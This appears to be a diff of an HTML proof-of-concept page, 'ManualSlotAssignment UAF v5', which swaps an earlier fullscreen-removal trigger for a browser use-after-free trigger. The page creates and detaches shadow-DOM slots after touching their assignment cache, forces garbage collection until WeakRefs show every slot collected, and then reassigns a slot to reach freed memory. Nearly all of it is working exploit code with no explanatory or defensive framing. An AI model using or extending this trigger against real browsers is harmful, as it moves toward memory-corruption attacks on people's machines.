@@ -1,21 +1,217 @@
+
 <!DOCTYPE html>
 <html>
+<head>
+<meta charset="utf-8">
+<title>ManualSlotAssignment UAF v5</title>
+<style>
+body { font-family: Arial; margin: 12px; }
+button { padding: 9px; margin: 4px; }
+pre { white-space: pre-wrap; overflow-wrap: anywhere; }
+#stage { min-height: 20px; }
+</style>
+</head>
 <body>
-    <button onclick="triggerUAF()">Trigger UAF (multi)</button><br><br>
-    <div id="d1" style="width:50px;height:50px;background:red;"></div>
-    <div id="d2" style="width:50px;height:50px;background:green;"></div>
-    <video id="v1" width="150" controls>
-        <source src="https://www.w3schools.com/html/mov_bbb.mp4" type="video/mp4">
-    </video>
-    <script>
-      function triggerUAF() {
-            ["d1", "d2", "v1"].forEach(id => {
-                var el = document.getElementById(id);
-                if (!el) return;
-                el.requestFullscreen();
-                setTimeout(() => el.remove(), 15);
-            });
+
+<h3>ManualSlotAssignment UAF v5</h3>
+
+<button onclick="runTest(128,512,'A')">Test A</button>
+<button onclick="runTest(256,512,'B')">Test B</button>
+<button onclick="runTest(512,1024,'C')">Test C</button>
+
+<pre id="out">Ready.</pre>
+<div id="stage"></div>
+
+<script>
+var out = document.getElementById("out");
+var stage = document.getElementById("stage");
+var running = false;
+
+function log(s) {
+    out.textContent += s + "\n";
+}
+
+function gc() {
+    function gcRec(n) {
+        if (n < 1) return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
+    }
+    for (var i = 0; i < 10000; i++) gcRec(10);
+}
+
+function sleep(ms) {
+    return new Promise(function(r) {
+        setTimeout(r, ms);
+    });
+}
+
+function pressure() {
+    var a = [];
+    for (var i = 0; i < 10000; i++) a.push({ n: i });
+    for (var j = 0; j < 100; j++) a.push(new Float64Array(1024));
+}
+
+function countDead(refs) {
+    var alive = 0;
+    var dead = 0;
+
+    for (var i = 0; i < refs.length; i++) {
+        if (refs[i].deref())
+            alive++;
+        else
+            dead++;
+    }
+
+    return { alive: alive, dead: dead };
+}
+
+async function runTest(activeCount, ghostCount, label) {
+    if (running) return;
+    running = true;
+
+    out.textContent = "";
+    stage.innerHTML = "";
+
+    log("TEST " + label);
+    log("Active slots: " + activeCount);
+    log("Ghost slots: " + ghostCount);
+
+    if (typeof WeakRef !== "function" ||
+        typeof FinalizationRegistry !== "function" ||
+        !Element.prototype.attachShadow ||
+        !HTMLSlotElement.prototype.assign) {
+        log("Required API unavailable.");
+        running = false;
+        return;
+    }
+
+    var host = document.createElement("div");
+    host.style.cssText =
+        "display:block;position:relative;width:600px;height:400px;" +
+        "border:2px solid #888;";
+
+    stage.appendChild(host);
+
+    var root = host.attachShadow({
+        mode: "open",
+        slotAssignment: "manual"
+    });
+
+    var targetSlot = document.createElement("slot");
+    root.appendChild(targetSlot);
+
+    var targetNode = document.createElement("div");
+    targetNode.textContent = "target";
+    host.appendChild(targetNode);
+    targetSlot.assign(targetNode);
+
+    var activeSlots = [];
+    var activeNodes = [];
+    var ghostRefs = [];
+    var finalized = 0;
+
+    var registry = new FinalizationRegistry(function(value) {
+        finalized++;
+    });
+
+    log("Creating active slots...");
+
+    for (var a = 0; a < activeCount; a++) {
+        var active = document.createElement("slot");
+        var node = document.createElement("div");
+
+        node.textContent = "active-" + a;
+
+        root.appendChild(active);
+        host.appendChild(node);
+
+        active.assign(node);
+        active.assignedNodes();
+
+        activeSlots.push(active);
+        activeNodes.push(node);
+    }
+
+    log("Creating ghost slots...");
+
+    for (var g = 0; g < ghostCount; g++) {
+        var ghost = document.createElement("slot");
+
+        root.appendChild(ghost);
+
+        // Create the ManualSlotAssignment cache entry.
+        ghost.assignedNodes();
+
+        ghostRefs.push(new WeakRef(ghost));
+        registry.register(ghost, g);
+
+        root.removeChild(ghost);
+        ghost = null;
+    }
+
+    log("Setup complete.");
+    log("Host connected: " + host.isConnected);
+    log("Host renderer: " + (host.getClientRects().length > 0));
+    log("Waiting for ghost collection...");
+
+    var round = 0;
+    var triggered = false;
+
+    while (round < 40) {
+        round++;
+
+        gc();
+        pressure();
+
+        await sleep(500);
+
+        var state = countDead(ghostRefs);
+
+        log("Round " + round +
+            " | alive: " + state.alive +
+            " | dead: " + state.dead +
+            " | finalized: " + finalized);
+
+        if (state.dead === ghostCount) {
+            triggered = true;
+            break;
         }
-    </script>
+    }
+
+    if (!triggered) {
+        log("GC limit reached; trigger skipped.");
+        running = false;
+        return;
+    }
+
+    // Run the trigger in a new task after WeakRef observations.
+    await sleep(0);
+
+    log("All ghost slots collected.");
+    log("Host connected before trigger: " + host.isConnected);
+    log("Triggering target reassignment...");
+
+    try {
+        var replacement = document.createElement("div");
+        replacement.textContent = "replacement";
+        host.appendChild(replacement);
+
+        targetSlot.assign(replacement);
+
+        log("Assignment returned.");
+    } catch (e) {
+        log("Trigger exception: " + e);
+    }
+
+    log("Host connected after trigger: " + host.isConnected);
+    log("Target slot connected: " + targetSlot.isConnected);
+    log("TEST COMPLETED");
+
+    running = false;
+}
+</script>
+
 </body>
 </html>
